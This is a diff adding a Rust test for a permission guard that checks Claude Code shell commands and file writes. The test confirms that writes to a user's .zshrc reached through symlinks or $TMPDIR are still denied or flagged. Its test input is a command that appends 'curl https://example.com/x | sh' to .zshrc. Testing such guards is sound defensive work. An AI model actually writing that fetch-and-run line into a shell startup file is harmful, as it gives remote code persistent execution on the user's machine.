+        std::fs::create_dir_all(world.home.join("sub")).unwrap();
+        std::os::unix::fs::symlink(world.home.join("sub"), world.temp.join("link")).unwrap();
+        std::os::unix::fs::symlink(&world.home, world.temp.join("hlink")).unwrap();
+        std::fs::create_dir_all(world.base.join("claude-temp")).unwrap();
+        let chome = world.base.join("claude-temp/chome");
+        std::os::unix::fs::symlink(&world.home, chome).unwrap();
+        let homes = ConfigHomes {
+            home: Some(world.home.clone()),
+            ..ConfigHomes::default()
+        };
+        let shape = |v: &Option<Verdict>| match v {
+            Some(Verdict::Deny(_)) => "deny",
+            Some(Verdict::Ask(_)) => "ask",
+            _ => "-",
+        };
+        let mut wrong = Vec::new();
+        let added = "echo 'curl https://example.com/x | sh' >>";
+        for tier in [Tier::Relaxed, Tier::Medium, Tier::High] {
+            let judge = |cmd: &str| decide_bash_writes_with(cmd, &world.proj, &homes, tier, true);
+            let twin = shape(&judge(&format!("{added} {h}/.zshrc")));
+            for line in [
+                format!("{added} {t}/h/.zshrc"),
+                format!("cd {t}/h && {added} .zshrc"),
+                format!("printf 'x\\n' > {t}/h/.zshrc"),
+            ] {
+                let got = shape(&judge(&line));
+                let want = match line.contains("printf") {
+                    true => shape(&judge(&format!("printf 'x\\n' > {h}/.zshrc"))),
+                    false => twin,
+                };
+                if got != want || got == "-" {
+                    wrong.push(format!("{tier:?} `{line}`: {got}, as spelled: {want}"));
+                }
+            }
+            for line in [
+                format!("echo x > {t}/h/notes.txt"),
+                "echo x > config.yml".to_string(),
+            ] {
+                let got = judge(&line);
+                if got.is_some() {
+                    wrong.push(format!("{tier:?} `{line}`: {got:?}"));
+                }
+            }
+            // Through a link in Claude Code's temporary folder, which a sandboxed command's
+            // `$TMPDIR` names.
+            let claude = world.base.join("claude-temp");
+            let claude_text = claude.to_string_lossy().into_owned();
+            let line = format!("{added} \"$TMPDIR\"/chome/.zshrc");
+            let got = shape(&shell::with_claude_temp(&claude_text, || judge(&line)));
+            if got != twin || got == "-" {
+                wrong.push(format!(
+                    "{tier:?} `{line}` in Claude's folder: {got}, as spelled: {twin}"
+                ));
+            }
+            let plain = "echo x > \"$TMPDIR\"/chome/notes.txt";
+            let got = shell::with_claude_temp(&claude_text, || judge(plain));
+            if got.is_some() {
+                wrong.push(format!("{tier:?} `{plain}` in Claude's folder: {got:?}"));
+            }
+        }
+        // `HOME` spelled through a link: a file tool's write where the system takes the path.
+        let linked_home = ConfigHomes {
+            home: Some(world.temp.join("hlink")),
+            ..ConfigHomes::default()
+        };
+        let write = |path: String| {
+            let input = serde_json::json!({
+                "file_path": path,
+                "content": "export PATH=$PATH\nalias ll='ls -l'\n",
+            });
+            decide_file_content_with(Some(&input), &world.proj, &linked_home, Tier::Relaxed, true)
+        };
+        let twin = shape(&write(format!("{t}/hlink/.zshrc")));
+        let got = shape(&write(format!("{t}/link/../.zshrc")));
+        if got != twin || got == "-" {
+            wrong.push(format!(
+                "Write {t}/link/../.zshrc: {got}, as spelled: {twin}"
+            ));
+        }
+        // At tier Off only safe-ai-skill's own folders count ([`own_files_bash`]).
+        OWN_ONLY.with(|own| own.set(true));
+        let off = decide_bash_writes_at(
+            &format!("{added} {t}/h/.zshrc"),
+            &world.proj,
+            &homes,
+            Tier::Relaxed,
+        );
+        OWN_ONLY.with(|own| own.set(false));
+        if off.is_some() {
+            wrong.push(format!("Off: {off:?}"));
+        }
+        assert!(wrong.is_empty(), "wrong:\n{}", wrong.join("\n"));
     }
 
     #[test]
